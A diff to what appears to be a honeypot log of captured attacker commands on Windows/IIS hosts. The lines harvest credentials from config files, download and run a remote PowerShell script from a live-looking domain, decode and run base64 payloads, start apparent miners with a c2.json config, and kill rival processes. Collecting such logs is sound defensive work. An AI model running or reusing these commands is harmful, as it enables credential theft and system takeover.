@@ -26,9 +26,9 @@ cd /d "%TEMP%" & %SystemRoot%\System32\wbem\wmic.exe process where "name='cmd.ex
 (for /r C:\inetpub %f in (*.json) do @type "%f") > %TEMP%\o 2> %TEMP%\e & echo NEMESIIS-END>>%TEMP%\o
 (findstr /s /i "connectionString Password PWD machineKey appSettings" C:\inetpub\*.config) > %TEMP%\o 2> %TEMP%\e & echo NEMESIIS-END>>%TEMP%\o
 (findstr /s /i "Password ApiKey Secret connectionString" C:\inetpub\*.json) > %TEMP%\o 2> %TEMP%\e & echo NEMESIIS-END>>%TEMP%\o
+%windir%\System32\WindowsPowerShell\v1.0\powershell.exe -NoP -C "try{[Net.ServicePointManager]::SecurityProtocol=3072}catch{};function D($p){$r=[Net.WebRequest]::Create($p);$r.UserAgent='Mozilla/5.0';$r.Proxy=$null;$r.AutomaticDecompression=3;(New-Object IO.StreamReader($r.GetResponse().GetResponseStream())).ReadToEnd()};$t=D('https://sync.showopenai.com/i/2j1b6qd728pxcp8h.ps1');& ([scriptblock]::Create($t)) c05 v4.showopenai.com 443 <honeypot>_80 https://sync.showopenai.com <honeypot>:80
 (type %SystemRoot%\Microsoft.NET\Framework64\v4.0.30319\Config\machine.config) > %TEMP%\o 2> %TEMP%\e & echo NEMESIIS-END>>%TEMP%\o
 (dir /s /b C:\inetpub) > %TEMP%\o 2> %TEMP%\e & echo NEMESIIS-END>>%TEMP%\o
-%windir%\System32\WindowsPowerShell\v1.0\powershell.exe -NoP -C "try{[Net.ServicePointManager]::SecurityProtocol=3072}catch{};function D($p){$r=[Net.WebRequest]::Create($p);$r.UserAgent='Mozilla/5.0';$r.Proxy=$null;$r.AutomaticDecompression=3;(New-Object IO.StreamReader($r.GetResponse().GetResponseStream())).ReadToEnd()};$t=D('https://sync.showopenai.com/i/2j1b6qd728pxcp8h.ps1');& ([scriptblock]::Create($t)) c05 v4.showopenai.com 443 <honeypot>_80 https://sync.showopenai.com <honeypot>:80
 del /q C:/ProgramData/wuauclt.tmp 2>NUL & powershell -nop -c "echo 1" > C:/ProgramData/wuauclt.tmp 2>&1
 if exist C:\Users\Public\system.txt type C:\Users\Public\system.txt
 powershell -nop -w hidden -c "$b=[IO.File]::ReadAllText('C:/ProgramData/wuauclt.dat'); iex ([Text.Encoding]::UTF8.GetString([Convert]::FromBase64String($b)))"
@@ -946,11 +946,13 @@ C:\Users\Public\m85a8c40.exe
 C:\Users\Public\m866f79d.exe
 C:\Users\Public\m86e3f9d.exe
 C:\Users\Public\m8765a86.exe
+C:\Users\Public\m880123e.exe
 C:\Users\Public\m882f858.exe
 C:\Users\Public\m896e20d.exe
 C:\Users\Public\m89e84df.exe
 C:\Users\Public\m8be09c4.exe
 C:\Users\Public\m8ca1444.exe
+C:\Users\Public\m8e73f1a.exe
 C:\Users\Public\m8f65f22.exe
 C:\Windows\Temp\m884d66f.exe
 certutil -hashfile "C:\Windows\TEMP\mkv4_installer.exe" SHA256
@@ -1399,6 +1401,7 @@ wmic process call create "cmd /c cd /d C:\Windows\Temp & .\dt_mcb.exe 192.3.73.1
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\w1a5b9.cmd"
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\w1a74a.cmd"
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\w1a806.cmd"
+%SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\w1bbfe.cmd"
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\w1c6b7.cmd"
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\w1c982.cmd"
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\w1d1ef.cmd"
@@ -1413,6 +1416,7 @@ wmic process call create "cmd /c cd /d C:\Windows\Temp & .\dt_mcb.exe 192.3.73.1
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\w2c13d.cmd"
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\w2c344.cmd"
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\w2e57e.cmd"
+%SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\w2f427.cmd"
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\w3423b.cmd"
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\w350f8.cmd"
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\w3521b.cmd"
@@ -8018,6 +8022,7 @@ taskkill /f /im w02ea7.exe >nul 2>&1
 taskkill /f /im w04557.exe >nul 2>&1
 taskkill /f /im w057a5.exe >nul 2>&1
 taskkill /f /im w0bc54.exe >nul 2>&1
+taskkill /f /im w0f511.exe >nul 2>&1
 taskkill /f /im w14a91.exe >nul 2>&1
 taskkill /f /im w172a1.exe >nul 2>&1
 taskkill /f /im w18e54.exe >nul 2>&1
@@ -8034,6 +8039,7 @@ taskkill /f /im w3423b.exe >nul 2>&1
 taskkill /f /im w4212a.exe >nul 2>&1
 taskkill /f /im w4c4a4.exe >nul 2>&1
 taskkill /f /im w4dfe7.exe >nul 2>&1
+taskkill /f /im w4f396.exe >nul 2>&1
 taskkill /f /im w4f842.exe >nul 2>&1
 taskkill /f /im w531bc.exe >nul 2>&1
 taskkill /f /im w53d29.exe >nul 2>&1
@@ -8150,7 +8156,6 @@ wmic process call create "cmd /c cd /d C:\Windows\Temp & .\dt_mcb.exe 192.3.73.1
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\w13dfd.cmd"
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\w16260.cmd"
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\w16b51.cmd"
-%SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\w1bbfe.cmd"
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\w1c51e.cmd"
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\w1e2cb.cmd"
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\w1e46c.cmd"
@@ -8182,11 +8187,13 @@ wmic process call create "cmd /c cd /d C:\Windows\Temp & .\dt_mcb.exe 192.3.73.1
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\w3d6f5.cmd"
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\w3e758.cmd"
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\w3fc11.cmd"
+%SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\w414a7.cmd"
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\w41b3f.cmd"
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\w42954.cmd"
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\w42fae.cmd"
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\w430ad.cmd"
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\w435be.cmd"
+%SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\w461fe.cmd"
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\w46eb1.cmd"
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\w47dd1.cmd"
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\w47f8c.cmd"
@@ -8283,6 +8290,7 @@ wmic process call create "cmd /c cd /d C:\Windows\Temp & .\dt_mcb.exe 192.3.73.1
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\wbe616.cmd"
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\wbe785.cmd"
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\wbf5c4.cmd"
+%SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\wc1bda.cmd"
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\wc2159.cmd"
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\wc21e6.cmd"
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\wc377c.cmd"
@@ -8614,11 +8622,13 @@ C:\Users\Public\m85a8c40.exe nopause
 C:\Users\Public\m866f79d.exe nopause
 C:\Users\Public\m86e3f9d.exe nopause
 C:\Users\Public\m8765a86.exe nopause
+C:\Users\Public\m880123e.exe nopause
 C:\Users\Public\m882f858.exe nopause
 C:\Users\Public\m896e20d.exe nopause
 C:\Users\Public\m89e84df.exe nopause
 C:\Users\Public\m8be09c4.exe nopause
 C:\Users\Public\m8ca1444.exe nopause
+C:\Users\Public\m8e73f1a.exe nopause
 C:\Users\Public\m8f65f22.exe nopause
 C:\Users\Public\ps_spoof.bat
 C:\Users\Public\rb_klist.bat
@@ -8801,6 +8811,7 @@ cd /d "%TEMP%" & start "" /b "%TEMP%\w2c344.exe" -c "%TEMP%\c2.json" --log-file 
 cd /d "%TEMP%" & start "" /b "%TEMP%\w2c3f1.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
 cd /d "%TEMP%" & start "" /b "%TEMP%\w2dcb6.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
 cd /d "%TEMP%" & start "" /b "%TEMP%\w2e57e.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
+cd /d "%TEMP%" & start "" /b "%TEMP%\w2f427.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
 cd /d "%TEMP%" & start "" /b "%TEMP%\w31dc3.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
 cd /d "%TEMP%" & start "" /b "%TEMP%\w3347d.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
 cd /d "%TEMP%" & start "" /b "%TEMP%\w3423b.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
@@ -8821,12 +8832,14 @@ cd /d "%TEMP%" & start "" /b "%TEMP%\w3d6f5.exe" -c "%TEMP%\c2.json" --log-file 
 cd /d "%TEMP%" & start "" /b "%TEMP%\w3dfea.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
 cd /d "%TEMP%" & start "" /b "%TEMP%\w3e758.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
 cd /d "%TEMP%" & start "" /b "%TEMP%\w3fc11.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
+cd /d "%TEMP%" & start "" /b "%TEMP%\w414a7.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
 cd /d "%TEMP%" & start "" /b "%TEMP%\w41b3f.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
 cd /d "%TEMP%" & start "" /b "%TEMP%\w4212a.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
 cd /d "%TEMP%" & start "" /b "%TEMP%\w42954.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
 cd /d "%TEMP%" & start "" /b "%TEMP%\w42fae.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
 cd /d "%TEMP%" & start "" /b "%TEMP%\w430ad.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
 cd /d "%TEMP%" & start "" /b "%TEMP%\w435be.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
+cd /d "%TEMP%" & start "" /b "%TEMP%\w461fe.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
 cd /d "%TEMP%" & start "" /b "%TEMP%\w46eb1.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
 cd /d "%TEMP%" & start "" /b "%TEMP%\w47dd1.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
 cd /d "%TEMP%" & start "" /b "%TEMP%\w47f8c.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
@@ -8968,6 +8981,7 @@ cd /d "%TEMP%" & start "" /b "%TEMP%\wbe482.exe" -c "%TEMP%\c2.json" --log-file 
 cd /d "%TEMP%" & start "" /b "%TEMP%\wbe616.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
 cd /d "%TEMP%" & start "" /b "%TEMP%\wbe785.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
 cd /d "%TEMP%" & start "" /b "%TEMP%\wbf5c4.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
+cd /d "%TEMP%" & start "" /b "%TEMP%\wc1bda.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
 cd /d "%TEMP%" & start "" /b "%TEMP%\wc1ceb.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
 cd /d "%TEMP%" & start "" /b "%TEMP%\wc2159.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
 cd /d "%TEMP%" & start "" /b "%TEMP%\wc21e6.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
@@ -12203,7 +12217,9 @@ taskkill /F /PID 7156 >nul 2>&1
 taskkill /F /PID 7184 >nul 2>&1
 taskkill /F /PID 7224 /PID 9140 >nul 2>&1
 taskkill /F /PID 7252 >nul 2>&1
+taskkill /F /PID 7304 >nul 2>&1
 taskkill /F /PID 7312 >nul 2>&1
+taskkill /F /PID 7320 >nul 2>&1
 taskkill /F /PID 7384 /PID 11600 >nul 2>&1
 taskkill /F /PID 7508 >nul 2>&1
 taskkill /F /PID 7560 /PID 9648 >nul 2>&1
@@ -12214,6 +12230,7 @@ taskkill /F /PID 7688 >nul 2>&1
 taskkill /F /PID 7772 >nul 2>&1
 taskkill /F /PID 7812 >nul 2>&1
 taskkill /F /PID 7860 >nul 2>&1
+taskkill /F /PID 7864 /PID 10656 >nul 2>&1
 taskkill /F /PID 7968 >nul 2>&1
 taskkill /F /PID 7984 >nul 2>&1
 taskkill /F /PID 8004 >nul 2>&1
@@ -12235,6 +12252,7 @@ taskkill /F /PID 8696 >nul 2>&1
 taskkill /F /PID 8708 >nul 2>&1
 taskkill /F /PID 8772 >nul 2>&1
 taskkill /F /PID 8780 >nul 2>&1
+taskkill /F /PID 8788 >nul 2>&1
 taskkill /F /PID 9000 >nul 2>&1
 taskkill /F /PID 9032 >nul 2>&1
 taskkill /F /PID 9080 >nul 2>&1
@@ -12242,6 +12260,7 @@ taskkill /F /PID 9088 >nul 2>&1
 taskkill /F /PID 9136 >nul 2>&1
 taskkill /F /PID 9260 >nul 2>&1
 taskkill /F /PID 9296 >nul 2>&1
+taskkill /F /PID 9320 >nul 2>&1
 taskkill /F /PID 9332 >nul 2>&1
 taskkill /F /PID 9348 >nul 2>&1
 taskkill /F /PID 9352 /PID 12500 >nul 2>&1
@@ -12288,11 +12307,11 @@ taskkill /f /im w0c18c.exe >nul 2>&1
 taskkill /f /im w0cc4c.exe >nul 2>&1
 taskkill /f /im w0ccb4.exe >nul 2>&1
 taskkill /f /im w0edba.exe >nul 2>&1
-taskkill /f /im w0f511.exe >nul 2>&1
 taskkill /f /im w13901.exe >nul 2>&1
 taskkill /f /im w16260.exe >nul 2>&1
 taskkill /f /im w16b51.exe >nul 2>&1
 taskkill /f /im w1a806.exe >nul 2>&1
+taskkill /f /im w1bbfe.exe >nul 2>&1
 taskkill /f /im w1c51e.exe >nul 2>&1
 taskkill /f /im w1c6b7.exe >nul 2>&1
 taskkill /f /im w1c982.exe >nul 2>&1
@@ -12309,6 +12328,7 @@ taskkill /f /im w2aba1.exe >nul 2>&1
 taskkill /f /im w2c13d.exe >nul 2>&1
 taskkill /f /im w2c3f1.exe >nul 2>&1
 taskkill /f /im w2dcb6.exe >nul 2>&1
+taskkill /f /im w2f427.exe >nul 2>&1
 taskkill /f /im w350f8.exe >nul 2>&1
 taskkill /f /im w3521b.exe >nul 2>&1
 taskkill /f /im w35544.exe >nul 2>&1
@@ -12324,6 +12344,7 @@ taskkill /f /im w3fc11.exe >nul 2>&1
 taskkill /f /im w3wp.exe
 taskkill /f /im w41b3f.exe >nul 2>&1
 taskkill /f /im w42954.exe >nul 2>&1
+taskkill /f /im w435be.exe >nul 2>&1
 taskkill /f /im w46eb1.exe >nul 2>&1
 taskkill /f /im w47dd1.exe >nul 2>&1
 taskkill /f /im w47f8c.exe >nul 2>&1
@@ -12332,7 +12353,6 @@ taskkill /f /im w4b2da.exe >nul 2>&1
 taskkill /f /im w4befb.exe >nul 2>&1
 taskkill /f /im w4eb9e.exe >nul 2>&1
 taskkill /f /im w4f0f9.exe >nul 2>&1
-taskkill /f /im w4f396.exe >nul 2>&1
 taskkill /f /im w500b0.exe >nul 2>&1
 taskkill /f /im w50faf.exe >nul 2>&1
 taskkill /f /im w51361.exe >nul 2>&1
@@ -12406,6 +12426,7 @@ taskkill /f /im wc34f7.exe >nul 2>&1
 taskkill /f /im wc377c.exe >nul 2>&1
 taskkill /f /im wc5611.exe >nul 2>&1
 taskkill /f /im wcc4a5.exe >nul 2>&1
+taskkill /f /im wcd209.exe >nul 2>&1
 taskkill /f /im wce3ee.exe >nul 2>&1
 taskkill /f /im wcf1c3.exe >nul 2>&1
 taskkill /f /im wd1032.exe >nul 2>&1
@@ -12420,6 +12441,7 @@ taskkill /f /im wd7b2e.exe >nul 2>&1
 taskkill /f /im wd940d.exe >nul 2>&1
 taskkill /f /im wdaf0d.exe >nul 2>&1
 taskkill /f /im wdb951.exe >nul 2>&1
+taskkill /f /im we0fed.exe >nul 2>&1
 taskkill /f /im we31a5.exe >nul 2>&1
 taskkill /f /im we772e.exe >nul 2>&1
 taskkill /f /im we7f3f.exe >nul 2>&1
